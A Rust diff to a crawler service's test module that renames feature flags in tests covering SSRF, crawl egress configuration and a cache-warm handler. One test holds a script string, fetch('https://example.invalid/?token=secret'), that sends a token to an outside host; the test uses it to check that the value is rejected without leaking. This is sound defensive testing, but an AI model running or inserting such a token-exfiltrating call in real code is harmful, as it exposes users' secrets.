@@ -2283,7 +2283,7 @@ mod tests {
     }
 
     #[tokio::test]
-    #[cfg(feature = "url-config-types")]
+    #[cfg(feature = "url-ingestion-types")]
     async fn should_reject_request_level_crawl_egress_config_without_leaking_value() {
         let secret_proxy = "http://user:secret@proxy.internal:8080";
         let body = serde_json::json!({
@@ -2314,7 +2314,7 @@ mod tests {
     }
 
     #[tokio::test]
-    #[cfg(feature = "url-config-types")]
+    #[cfg(feature = "url-ingestion-types")]
     async fn should_accept_safe_request_config_without_rejecting_materialized_crawl_defaults() {
         let body = serde_json::json!({
             "inputs": [{"text": "safe input"}],
@@ -2340,7 +2340,7 @@ mod tests {
     }
 
     #[tokio::test]
-    #[cfg(feature = "url-config-types")]
+    #[cfg(feature = "url-ingestion-types")]
     async fn should_apply_operator_crawl_egress_to_request_and_per_input_configs() {
         let body = serde_json::json!({
             "inputs": [{
@@ -2419,7 +2419,7 @@ mod tests {
         );
     }
 
-    #[cfg(feature = "url-config-types")]
+    #[cfg(feature = "url-ingestion-types")]
     fn assert_operator_crawl_egress(actual: &crawlberg::CrawlConfig, expected: &crawlberg::CrawlConfig) {
         assert_eq!(actual.ssrf.max_redirects, expected.ssrf.max_redirects);
         assert_eq!(actual.ssrf.scheme_allowlist, expected.ssrf.scheme_allowlist);
@@ -2435,7 +2435,7 @@ mod tests {
     }
 
     #[tokio::test]
-    #[cfg(feature = "url-config-types")]
+    #[cfg(feature = "url-ingestion-types")]
     async fn should_reject_crawl_egress_config_from_multipart_before_deserializing() {
         let secret_script = "fetch('https://example.invalid/?token=secret')";
         let config = serde_json::json!({
@@ -3004,7 +3004,7 @@ mod tests {
         );
     }
 
-    #[cfg(not(feature = "ner-onnx"))]
+    #[cfg(not(feature = "ner-ort"))]
     #[tokio::test]
     async fn test_cache_warm_handler_ner_request_without_feature_returns_400() {
         let app = test_router();
@@ -3025,8 +3025,8 @@ mod tests {
         let json: serde_json::Value = serde_json::from_slice(&body).unwrap();
         let error_msg = json["message"].as_str().unwrap_or("");
         assert!(
-            error_msg.contains("ner-onnx"),
-            "Expected missing ner-onnx validation error, got: {}",
+            error_msg.contains("ner-ort"),
+            "Expected missing ner-ort validation error, got: {}",
             error_msg
         );
     }
